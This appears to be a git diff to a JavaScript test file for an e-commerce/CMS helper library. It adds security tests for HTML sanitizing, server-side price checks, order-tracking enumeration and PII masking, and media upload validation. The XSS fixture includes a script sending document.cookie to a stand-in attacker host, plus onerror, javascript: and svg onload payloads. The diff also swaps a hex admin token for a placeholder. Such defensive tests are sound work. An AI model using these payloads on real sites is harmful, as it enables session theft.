@@ -12,6 +12,11 @@ import {
   calculateDiscountPercent,
   filterAndSortMagentoProducts,
   computeSalesAnalytics,
+  sanitizeEditorialHtml,
+  resolveAuthoritativeOrderItems,
+  filterAndMaskPublicTrackedOrders,
+  isValidOrderTrackingQuery,
+  validateMediaUpload,
 } from './wpHelpers';
 import {
   INITIAL_POSTS,
@@ -64,7 +69,7 @@ test('buildSitemapXml and buildRssXml generate valid XML structures', () => {
 });
 
 test('validateAdminCredentials authenticates quocduy240@gmail.com with ADMIN_TOKEN password', () => {
-  const envToken = '551673ba49354756f0152d204d567776';
+  const envToken = 'test-server-admin-token-2026';
   assert.equal(DEFAULT_ADMIN_EMAIL, 'quocduy240@gmail.com');
 
   const ok = validateAdminCredentials({
@@ -138,4 +143,90 @@ test('Magento filterAndSortMagentoProducts and computeSalesAnalytics work accura
   assert.equal(analytics.lowStockCount >= 3, true);
 });
 
+test('Security: sanitizeEditorialHtml neutralizes XSS scripts, event handlers, and javascript: URIs', () => {
+  const maliciousHtml = `
+    <h2>Bài viết Kiến trúc</h2>
+    <script>fetch('https://attacker.tld/steal?c=' + document.cookie)</script>
+    <img src="x" onerror="alert('XSS')" alt="Travertine" />
+    <a href="javascript:alert(1)" onclick="evil()">Liên kết</a>
+    <iframe src="https://evil.example.com"></iframe>
+    <svg onload="alert(2)"></svg>
+  `;
+  const cleaned = sanitizeEditorialHtml(maliciousHtml);
+  assert.equal(cleaned.includes('<script'), false);
+  assert.equal(cleaned.includes('onerror='), false);
+  assert.equal(cleaned.includes('onclick='), false);
+  assert.equal(cleaned.includes('javascript:'), false);
+  assert.equal(cleaned.includes('<iframe'), false);
+  assert.equal(cleaned.includes('<svg'), false);
+  assert.equal(cleaned.includes('<h2>Bài viết Kiến trúc</h2>'), true);
+});
 
+test('Security: resolveAuthoritativeOrderItems prevents client-side price tampering and negative quantity attacks', () => {
+  // Attempt to buy a 68,500,000 VND Chronograph watch (AUR-HOR-001) for 1 VND by tampering with client payload
+  const tamperedPayload = [
+    {
+      sku: 'AUR-HOR-001',
+      name: 'Tampered Watch',
+      price: 1,
+      qty: 2,
+    },
+  ];
+
+  const resolved = resolveAuthoritativeOrderItems(tamperedPayload, INITIAL_MAGENTO_PRODUCTS);
+  assert.equal(resolved.valid, true);
+  assert.equal(resolved.items.length, 1);
+  assert.equal(resolved.items[0].price, 68500000);
+  assert.equal(resolved.items[0].qty, 2);
+
+  // Attempt negative quantity or excess stock quantity
+  const negativeQty = resolveAuthoritativeOrderItems(
+    [{ sku: 'AUR-HOR-001', qty: -3 }],
+    INITIAL_MAGENTO_PRODUCTS
+  );
+  assert.equal(negativeQty.valid, false);
+
+  const excessStock = resolveAuthoritativeOrderItems(
+    [{ sku: 'AUR-HOR-001', qty: 999 }],
+    INITIAL_MAGENTO_PRODUCTS
+  );
+  assert.equal(excessStock.valid, false);
+});
+
+test('Security: filterAndMaskPublicTrackedOrders blocks BOLA substring enumeration and masks PII', () => {
+  // Single-character or partial prefix query must be rejected
+  assert.equal(isValidOrderTrackingQuery('0'), false);
+  assert.equal(isValidOrderTrackingQuery('AUR-2026'), false);
+  assert.deepEqual(filterAndMaskPublicTrackedOrders(INITIAL_MAGENTO_ORDERS, '09'), []);
+
+  // Exact order code succeeds and masks phone/email PII
+  const exactResults = filterAndMaskPublicTrackedOrders(INITIAL_MAGENTO_ORDERS, 'AUR-2026-8801');
+  assert.equal(exactResults.length, 1);
+  assert.equal(exactResults[0].order_code, 'AUR-2026-8801');
+  assert.equal(exactResults[0].customer_phone.includes('****'), true);
+  assert.equal(exactResults[0].customer_email.includes('***@'), true);
+});
+
+test('Security: validateMediaUpload blocks SVG/HTML XSS uploads and oversized files', () => {
+  const safeJpg = validateMediaUpload({
+    fileName: 'Stone Lamp 2026.JPG',
+    mimeType: 'image/jpeg',
+    byteLength: 245000,
+  });
+  assert.equal(safeJpg.valid, true);
+  assert.equal(safeJpg.safeExt, 'jpg');
+
+  const maliciousSvg = validateMediaUpload({
+    fileName: 'exploit.svg',
+    mimeType: 'image/svg+xml',
+    byteLength: 1200,
+  });
+  assert.equal(maliciousSvg.valid, false);
+
+  const oversizedFile = validateMediaUpload({
+    fileName: 'banner.png',
+    mimeType: 'image/png',
+    byteLength: 10 * 1024 * 1024,
+  });
+  assert.equal(oversizedFile.valid, false);
+});
